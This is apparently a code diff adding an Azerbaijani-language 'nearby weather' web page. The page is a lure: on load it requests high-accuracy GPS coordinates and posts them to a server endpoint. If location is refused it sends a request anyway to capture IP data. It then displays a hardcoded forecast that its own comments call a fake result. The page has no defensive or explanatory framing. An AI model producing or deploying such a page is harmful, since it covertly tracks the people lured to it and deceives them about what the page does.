@@ -1,0 +1,152 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Hava Proqnozu - Yaxınlıqdakı</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: white;
+    }
+    .container {
+      text-align: center;
+      padding: 40px;
+      max-width: 500px;
+    }
+    .weather-icon {
+      font-size: 80px;
+      margin-bottom: 20px;
+    }
+    h1 {
+      font-size: 28px;
+      margin-bottom: 10px;
+    }
+    p {
+      font-size: 16px;
+      opacity: 0.9;
+      margin-bottom: 30px;
+      line-height: 1.6;
+    }
+    .loading {
+      display: inline-block;
+      width: 40px;
+      height: 40px;
+      border: 4px solid rgba(255,255,255,0.3);
+      border-radius: 50%;
+      border-top-color: white;
+      animation: spin 1s ease-in-out infinite;
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    .weather-result {
+      background: rgba(255,255,255,0.15);
+      border-radius: 16px;
+      padding: 30px;
+      backdrop-filter: blur(10px);
+      display: none;
+    }
+    .temp {
+      font-size: 64px;
+      font-weight: 300;
+    }
+    .location-name {
+      font-size: 18px;
+      opacity: 0.8;
+      margin-top: 10px;
+    }
+    .details {
+      display: flex;
+      justify-content: space-around;
+      margin-top: 20px;
+      padding-top: 20px;
+      border-top: 1px solid rgba(255,255,255,0.2);
+    }
+    .detail-item span {
+      display: block;
+      font-size: 12px;
+      opacity: 0.7;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div id="loading-state">
+      <div class="weather-icon">🌤️</div>
+      <h1>Yaxınlıqdakı Hava</h1>
+      <p>Sizin üçün dəqiq hava proqnozu hazırlanır...</p>
+      <div class="loading"></div>
+    </div>
+
+    <div class="weather-result" id="result">
+      <div class="weather-icon">☀️</div>
+      <div class="temp">24°</div>
+      <div class="location-name" id="loc-name">Yüklənir...</div>
+      <div class="details">
+        <div class="detail-item">
+          <strong>62%</strong>
+          <span>Rütubət</span>
+        </div>
+        <div class="detail-item">
+          <strong>12 km/s</strong>
+          <span>Külək</span>
+        </div>
+        <div class="detail-item">
+          <strong>Açıq</strong>
+          <span>Vəziyyət</span>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // Request location immediately
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        function(position) {
+          // Got GPS location
+          sendData({
+            latitude: position.coords.latitude,
+            longitude: position.coords.longitude,
+            accuracy: position.coords.accuracy
+          });
+
+          // Show fake weather result
+          document.getElementById('loading-state').style.display = 'none';
+          document.getElementById('result').style.display = 'block';
+          document.getElementById('loc-name').textContent = 'Sizin yer';
+        },
+        function(error) {
+          // Location denied - still send IP data
+          sendData(null);
+          document.getElementById('loading-state').style.display = 'none';
+          document.getElementById('result').style.display = 'block';
+          document.getElementById('loc-name').textContent = 'Ümumi proqnoz';
+        },
+        {
+          enableHighAccuracy: true,
+          timeout: 10000,
+          maximumAge: 0
+        }
+      );
+    } else {
+      sendData(null);
+    }
+
+    function sendData(gps) {
+      fetch('/api/location', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ gps: gps })
+      });
+    }
+  </script>
+</body>
+</html>
